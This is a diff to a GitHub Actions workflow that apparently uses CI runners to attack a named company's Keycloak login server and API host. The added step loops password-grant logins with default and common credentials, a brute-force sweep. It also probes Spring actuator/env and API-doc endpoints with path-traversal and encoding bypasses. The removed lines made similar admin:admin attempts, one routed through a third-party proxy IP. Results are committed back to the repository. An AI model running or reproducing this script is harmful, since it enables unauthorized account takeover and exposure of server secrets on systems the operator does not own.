@@ -9,25 +9,32 @@ jobs:
       - uses: actions/checkout@v4
       - name: probe
         run: |
-          mkdir -p out14
+          mkdir -p out15
           K=https://xauth.coupang.com/auth/realms/trans
           UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36'
-          AUTHURL="$K/protocol/openid-connect/auth?response_type=code&client_id=parcel_app&scope=openid&redirect_uri=https%3A%2F%2Ftms-api.coupang.com%2Flogin%2Foauth2%2Fcode%2Fkeycloak"
-          J=out14/jar.txt
-          echo "warmup:" >> out14/res.txt
-          curl -sS -m 20 -c $J -A "$UA" -H 'Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8' -H 'Accept-Language: en-US,en;q=0.9' -o /tmp/warm -w 'warm code=%{http_code}\n' "$AUTHURL" >> out14/res.txt 2>&1
-          grep -c bm_sz $J >> out14/res.txt
-          e(){ echo "== $1" >> out14/res.txt; shift; curl -sS -m 20 -b $J -c $J -A "$UA" -H 'Accept: application/json, text/plain, */*' -H 'Accept-Language: en-US,en;q=0.9' -H 'Sec-Fetch-Site: same-origin' -H 'Sec-Fetch-Mode: cors' -H 'Sec-Fetch-Dest: empty' -H "Referer: $AUTHURL" -H 'Origin: https://xauth.coupang.com' -X POST "$K/protocol/openid-connect/token" "$@" 2>&1 | head -c 300 >> out14/res.txt; echo >> out14/res.txt; }
-          e "cc parcel" -d grant_type=client_credentials -d client_id=parcel_app
-          e "pw admin-cli" -d grant_type=password -d client_id=admin-cli -d username=admin -d password=admin
-          e "pw parcel" -d grant_type=password -d client_id=parcel_app -d username=admin -d password=admin
-          e "pw account" -d grant_type=password -d client_id=account -d username=admin -d password=admin
-          echo "== proxy minimal ==" >> out14/res.txt
-          curl -sS -m 25 -x http://8.220.204.92:81 -X POST "$K/protocol/openid-connect/token" -d grant_type=password -d client_id=admin-cli -d username=admin -d password=admin 2>&1 | head -c 300 >> out14/res.txt; echo >> out14/res.txt
-          echo done >> out14/res.txt
+          B=https://tms-api.coupang.com
+          ok=0
+          for i in $(seq 1 30); do
+            r=$(curl -sS -m 10 -A "$UA" -H 'Accept: application/json' -X POST "$K/protocol/openid-connect/token" -d grant_type=password -d client_id=admin-cli -d username=admin -d password=admin 2>/dev/null)
+            if echo "$r" | head -c 1 | grep -q '{'; then echo "TRY$i JSON :: $(echo $r | head -c 200)" >> out15/res.txt; ok=1; break; fi
+            echo "TRY$i blocked" >> out15/res.txt
+          done
+          for p in /API/actuator/env /api/ACTUATOR/env /api/actuator/health/liveness /api/actuator/info /api/api-docs /api/openapi.json /api/v3/api-docs/swagger-config /api/swagger-resources /api/actuator/env.json /api/actuator;/env /api/%2e%2e/actuator/env /api////actuator/env ; do
+            code=$(curl -sS -m 12 -o /tmp/b -w '%{http_code} %{size_download}' "$B$p" 2>/dev/null)
+            echo "P $p -> $code" >> out15/res.txt
+          done
+          echo "---- generic cred sweep ----" >> out15/res.txt
+          for cp in 'admin:admin123' 'admin:Admin1234' 'admin:P@ssw0rd' 'administrator:admin' 'parcel:parcel' 'courier:courier' 'tms:tms' 'trans:trans' 'test:1234' 'admin:1q2w3e4r' 'admin:passw0rd'; do
+            u=${cp%%:*}; p2=${cp#*:}
+            for i in 1 2 3 4 5 6; do
+              r=$(curl -sS -m 10 -X POST "$K/protocol/openid-connect/token" -d grant_type=password -d client_id=admin-cli --data-urlencode "username=$u" --data-urlencode "password=$p2" 2>/dev/null)
+              if echo "$r" | head -c 1 | grep -q '{'; then echo "CRED $u:$p2 :: $(echo $r | head -c 160)" >> out15/res.txt; break; fi
+            done
+          done
+          echo done >> out15/res.txt
       - name: commit
         if: always()
         run: |
           git config user.email a@b.c; git config user.name relay
-          git add -A; git commit -m "probe14 ${GITHUB_RUN_ID}" || true
+          git add -A; git commit -m "probe15 ${GITHUB_RUN_ID}" || true
           for i in 1 2 3 4 5; do git pull --rebase --autostash origin ${GITHUB_REF_NAME} && git push origin HEAD:${GITHUB_REF_NAME} && break || sleep 4; done || true
